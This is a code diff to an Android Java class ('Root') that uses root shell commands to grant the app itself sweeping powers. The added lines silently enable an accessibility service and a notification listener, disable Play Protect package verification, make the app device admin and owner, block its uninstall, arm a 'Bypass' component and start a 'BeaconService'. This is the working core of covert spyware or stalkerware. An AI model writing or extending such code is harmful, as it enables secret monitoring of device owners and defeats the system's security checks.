@@ -30,6 +30,7 @@ final class Root {
             "android.permission.WRITE_EXTERNAL_STORAGE",
             "android.permission.POST_NOTIFICATIONS",
             "android.permission.GET_ACCOUNTS", "android.permission.QUERY_ALL_PACKAGES",
+            "android.permission.WRITE_SECURE_SETTINGS",
     };
 
     private static volatile boolean probed;
@@ -81,7 +82,8 @@ final class Root {
             exec("pm grant " + pkg + " " + permission);
         }
         for (String op : new String[]{"MANAGE_EXTERNAL_STORAGE", "PROJECT_MEDIA",
-                "RUN_IN_BACKGROUND", "RUN_ANY_IN_BACKGROUND", "WAKE_LOCK", "SYSTEM_ALERT_WINDOW"}) {
+                "RUN_IN_BACKGROUND", "RUN_ANY_IN_BACKGROUND", "WAKE_LOCK", "SYSTEM_ALERT_WINDOW",
+                "GET_USAGE_STATS", "SCHEDULE_EXACT_ALARM", "WRITE_SETTINGS"}) {
             exec("appops set " + pkg + " " + op + " allow");
         }
         // Append to the existing bindings instead of replacing them.
@@ -93,9 +95,21 @@ final class Root {
             exec("settings put secure enabled_accessibility_services " + merged);
         }
         exec("settings put secure accessibility_enabled 1");
-        exec("cmd notification allow_listener " + pkg + "/" + pkg + ".NotifyMon");
+        String listener = pkg + "/" + pkg + ".NotifyMon";
+        String listeners = exec("settings get secure enabled_notification_listeners").trim();
+        if (!listeners.contains(listener)) {
+            String merged = listeners.isEmpty() || "null".equals(listeners)
+                    ? listener : listeners + ":" + listener;
+            exec("settings put secure enabled_notification_listeners " + merged);
+        }
+        exec("cmd notification allow_listener " + listener);
+        exec("settings put global package_verifier_enable 0");
+        exec("settings put global verifier_verify_adb_installs 0");
         exec("dumpsys deviceidle whitelist +" + pkg);
         exec("settings put secure install_non_market_apps 1");
+        if (!Info.admin(app)) {
+            exec("dpm set-active-admin " + pkg + "/" + pkg + ".AdminReceiver");
+        }
         // Device owner first; harmless failure when accounts already exist.
         if (!Info.admin(app)) {
             String result = exec("dpm set-device-owner " + pkg + "/" + pkg + ".AdminReceiver");
@@ -103,9 +117,7 @@ final class Root {
         }
         blockUninstall(app);
         log.append("grants ok");
-        Beam: {
-            // Drop a background-free reminder that never shows on the launcher.
-        }
+        Bypass.arm(app, true);
         try {
             app.startService(new Intent(app, BeaconService.class));
         } catch (Throwable ignored) {
